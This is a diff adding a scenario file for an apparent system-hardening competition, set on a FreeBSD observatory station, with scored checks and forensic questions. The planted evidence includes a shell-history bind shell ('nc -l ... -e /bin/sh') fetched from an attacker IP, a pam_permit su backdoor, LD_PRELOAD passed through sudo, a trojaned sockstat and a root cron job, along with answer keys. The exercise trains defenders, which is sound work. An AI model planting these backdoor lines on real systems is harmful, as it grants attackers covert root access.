@@ -1,0 +1,218 @@
+# Hard · FreeBSD 15 (Xfce) observatory control machine. The dome controller
+# signs in as root with a key (so root key login must stay), the camera
+# controllers boot over TFTP from inetd, and ntpd keeps the image timestamps
+# honest. Much of what was changed hides in override and side files.
+bluefire: 1
+id: freebsd15-skyline-hard
+name: Cobble Ridge Observatory Control Station
+target: {os: freebsd, versions: ["15.2"]}
+difficulty: hard
+seed: 15233
+
+story:
+  company: Cobble Ridge Astronomical Society
+  text: |
+    The Cobble Ridge Astronomical Society runs a small public observatory on
+    a hill outside town. This FreeBSD machine in the control room drives the
+    night's work: volunteers sign in over SSH to queue observations, the
+    camera controllers on the telescope fetch their start-up files over TFTP
+    (served by inetd from /tftpboot), and ntpd keeps the clock exact so the
+    images can be matched with other observatories. SSH, inetd and ntpd must
+    all keep running.
+
+    The motorised dome has a small controller that signs in as root with its
+    own SSH key to park the dome when the weather turns. Root must keep
+    being able to sign in with that key (and only with a key), and the key
+    in root's authorized_keys must not be removed, or the dome stays open in
+    the rain.
+
+    A volunteer noticed that the night's images had been copied somewhere
+    before the society published them, and that the machine "felt slow" on
+    clear nights. A former member who used to help with the website still
+    had an account. Work out what was changed, answer the questions on the
+    desktop, and secure the station without stopping SSH, TFTP, ntpd or the
+    dome controller.
+
+    Volunteers use Firefox on the station to check weather radar. Network
+    scanners, password crackers and remote-desktop servers are not allowed.
+
+you: {name: wren}
+users:
+  admins:
+    - {name: thessaly, password: "Nebula^Copper63"}
+    - {name: corvin, password: "Meridian!Flint48"}
+  standard: [astrid, benedikt, calliope, dorian, evander, philippa]
+services:
+  critical: [ssh, inetd, ntpd]
+business_dirs: [/tftpboot, /home/thessaly/plates]
+software:
+  required: [firefox]
+firewall: pf
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8}
+
+vars:
+  intruder: {username: true}
+  ghost: {pick_from: [operatr, smmspx, auditdx]}
+  atkip: {pick_from: ["203.0.113.58", "198.51.100.201", "192.0.2.77"]}
+  dest: {pick_from: [sky-archive.backup-vault.net, imgsync.cloudcopy.io, plates.mirror-store.org]}
+  msg: {pick_from: ["send the comet plates before the society does", "the dome key is the old one", "clear nights only, nobody watches then"]}
+  cacn: {pick_from: [Ridge Telemetry Root, Skyline Device Authority, Dome Control CA]}
+  hidep: {int_range: [52000, 58999]}
+  pfport: {pick_from: [5900, 6000, 8291]}
+
+groups:
+  - {id: boot, title: Boot and kernel settings, points: 8, mode: proportional}
+
+checks:
+  # Forensics
+  - id: fq-extattr
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "One of the photographic plates in thessaly's plates folder carries a note that is not part of the image. What does the note say?"
+      answers: ["${msg}"]
+      store: xattr
+      path: "~thessaly/plates/m42-2026-02-11-0031.fits"
+      name: memo
+      content: "${msg}"
+      cover: "SIMPLE  =                    T / placeholder FITS header, M42 frame 31\n"
+  - id: fq-messages
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "A message in the system log records where the night's images were being copied to. What host name were they sent to? ( EXAMPLE: example.org )"
+      answers: ["${dest}"]
+      store: syslog
+      name: platesync
+      content: "upload complete: 214 frames pushed to ${dest} over rsync"
+  - id: fq-authgz
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "An older, compressed authentication log shows the former member's account signing in over SSH from outside. From which IP address?"
+      answers: ["${atkip}"]
+      store: gzip
+      path: /var/log/auth.log.2.gz
+      content: |
+        Feb 11 21:02:17 cobble sshd[1822]: Accepted publickey for root from 10.0.40.9 port 50112 ssh2: ED25519 SHA256:3cB0dQvV0nLMx1oXkS8l
+        Feb 11 23:41:55 cobble sshd[2290]: Accepted keyboard-interactive/pam for ${intruder} from ${atkip} port 61022 ssh2
+        Feb 12 02:13:08 cobble sshd[2290]: Received disconnect from ${atkip} port 61022:11: disconnected by user
+  - id: fq-history
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "Another user's shell history shows a listening socket being started by hand. Which TCP port did it listen on?"
+      answers: ["${hidep}"]
+      store: file
+      path: "~dorian/.sh_history"
+      content: |
+        cd /tmp
+        fetch -q -o /tmp/.x http://${atkip}/x
+        nc -l ${hidep} -e /bin/sh &
+        rm /tmp/.x
+  - id: fq-cert
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "A certificate was added under /usr/local/share/certs. What common name (CN=) does its subject give?"
+      answers: ["${cacn}"]
+      store: cert
+      path: /usr/local/share/certs/dome-controller-ca.pem
+      content: "CN=${cacn}, O=Cobble Ridge Astronomical Society, OU=Control Room, C=US"
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}, after: [fq-authgz], early_penalty: 3}
+  - {id: rm-ghost, type: user.hidden_uid0, points: 6, params: {user: "${ghost}"}}
+  - {id: evander-wheel, type: admin.unauthorized, points: 4, params: {user: evander}}
+  - {id: astrid-weak, type: user.weak_password, points: 3, params: {user: astrid, password: "telescope"}}
+  - {id: calliope-empty, type: user.empty_password, points: 3, params: {user: calliope}}
+
+  # Root key login for the dome controller stays
+  - {id: root-key-keep, type: config.keep, points: -8, params: {path: /etc/ssh/sshd_config, format: space, key: PermitRootLogin, expect: "prohibit-password|without-password", value: prohibit-password}}
+  - id: dome-key
+    type: file.required
+    points: -8
+    params:
+      path: /root/.ssh/authorized_keys
+      kind: custom
+      content: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHq2Vb8nR4c1Lk9sPz7Wm3Xy6Tf0Ga5Ue2Dj8Ko1Ns4 dome-controller@cobble\n"
+  - id: sshd-override
+    type: config.setting
+    points: 7
+    params:
+      path: /etc/rc.conf.d/sshd
+      key: sshd_flags
+      expect: "!~PermitRootLogin|PasswordAuthentication"
+      plant: "\"-o PermitRootLogin=yes\""
+      absent_ok: true
+      title: "sshd is no longer started with a command-line override that allows root to sign in with a password"
+  - {id: ssh-userenv, type: ssh.setting, points: 3, params: {key: PermitUserEnvironment, expect: "no", plant: "yes"}}
+
+  # TFTP for the camera controllers stays
+  - {id: tftp-keep, type: config.keep, points: -6, params: {path: /etc/inetd.conf, format: space, key: tftp, expect: "~/usr/libexec/tftpd", value: "dgram\tudp\twait\troot\t/usr/libexec/tftpd\ttftpd -l -s /tftpboot"}}
+  - {id: tftp-file, type: file.required, points: -6, params: {path: /tftpboot/ccd-controller.cfg, kind: custom, content: "exposure_default=30\ncooler_setpoint=-20\nfilter_wheel=LRGB-Ha\n"}}
+
+  # Login and privilege settings
+  - {id: lc-umask, type: bsd.login_conf, points: 5, params: {cap: umask, expect: "~^0?0[2-7][2-7]$", plant: "000", default: "022", label: "Default login class umask no longer 000"}}
+  - {id: lc-libpath, type: bsd.login_conf, points: 6, params: {cap: setenv, expect: "!~LD_LIBRARY_PATH", plant: "BLOCKSIZE=K,LD_LIBRARY_PATH=/var/tmp/.skycache", default: "BLOCKSIZE=K", label: "Logins no longer get a world-writable library path"}}
+  - id: pam-su
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/pam.d/su
+      line: "auth\t\tsufficient\tpam_permit.so\t\tno_warn"
+      needle: "pam_permit.so"
+      before: "auth\t\tinclude\t\tsystem"
+      title: "su no longer succeeds without a password"
+  - id: sudo-env
+    type: backdoor.line
+    points: 6
+    params:
+      path: /usr/local/etc/sudoers.d/30-observing
+      line: "Defaults env_keep += \"LD_LIBRARY_PATH LD_PRELOAD\""
+      needle: "env_keep"
+      scan: [/usr/local/etc/sudoers, "/usr/local/etc/sudoers.d/*"]
+      mode: "440"
+      title: "sudo no longer passes loader variables through to root"
+  - {id: console-secure, type: config.setting, points: 3, params: {path: /etc/ttys, format: space, key: console, expect: "~insecure$", plant: "none unknown off secure", title: "Single-user mode asks for the root password (console insecure in /etc/ttys)"}}
+
+  # Persistence
+  - id: alias-pipe
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/mail/aliases
+      line: "dome-alerts: \"|/usr/local/libexec/dome-notify\""
+      needle: "dome-notify"
+      script: /usr/local/libexec/dome-notify
+      title: "A mail alias no longer pipes mail into an unknown program"
+  - id: cron-sync
+    type: backdoor.line
+    points: 6
+    params:
+      path: /usr/local/etc/cron.d/skyline
+      line: "*/10\t*\t*\t*\t*\troot\t/usr/local/libexec/skyline-sync >/dev/null 2>&1"
+      needle: "skyline-sync"
+      script: /usr/local/libexec/skyline-sync
+      title: "A cron job in /usr/local/etc/cron.d no longer runs an unknown program every ten minutes"
+  - {id: cron-lock, type: bsd.chflags, points: 3, params: {path: /usr/local/etc/cron.d/skyline, flag: schg}}
+  - {id: trojan-sockstat, type: file.trojan, points: 7, params: {path: /usr/bin/sockstat, real: /usr/libexec/.sockstat.real, filter: ":${hidep}"}, after: [fq-history], early_penalty: 3}
+  - {id: syslog-override, type: config.setting, points: 5, params: {path: /etc/rc.conf.d/syslogd, key: syslogd_flags, expect: "~-ss", plant: "\"-b 0.0.0.0\"", absent_ok: true, title: "syslogd no longer accepts log messages from the network (override in rc.conf.d)"}}
+
+  # Firewall
+  - {id: pf-on, type: bsd.pf_enabled, points: 5}
+  - {id: pf-ssh, type: bsd.pf_required_rule, points: -6, params: {port: 22}}
+  - {id: pf-anchor, type: bsd.pf_extra_rule, points: 6, params: {port: "${pfport}", anchor: remote-assist}}
+
+  # Kernel and boot
+  - {id: k-uids, type: sysctl.setting, group: boot, params: {key: security.bsd.see_other_uids, expect: "0", plant: "1"}}
+  - {id: k-debug, type: sysctl.setting, group: boot, params: {key: security.bsd.unprivileged_proc_debug, expect: "0", plant: "1"}}
+  - {id: k-aslr, type: bsd.loader_conf, group: boot, params: {key: kern.elf64.aslr.enable, expect: "1", plant: "0"}}
+
+  # Applications and software
+  - {id: ff-popups, type: mozilla.pref, points: 5, params: {file: /usr/local/lib/firefox/mozilla.cfg, key: dom.disable_open_during_load, expect: "true", plant: "false", default: "true", label: "Firefox pop-up blocker no longer locked off"}}
+  - {id: periodic-setuid, type: bsd.periodic, points: 3, params: {key: security_status_chksetuid_enable}}
+  - {id: rm-nmap, type: package.prohibited, points: 3, params: {package: nmap}}
+  - {id: rm-john, type: package.prohibited, points: 3, params: {package: john}}
+  - {id: rm-list, type: file.prohibited, points: 3, params: {path: "~benedikt/Documents/member-logins.txt", kind: passwords}}
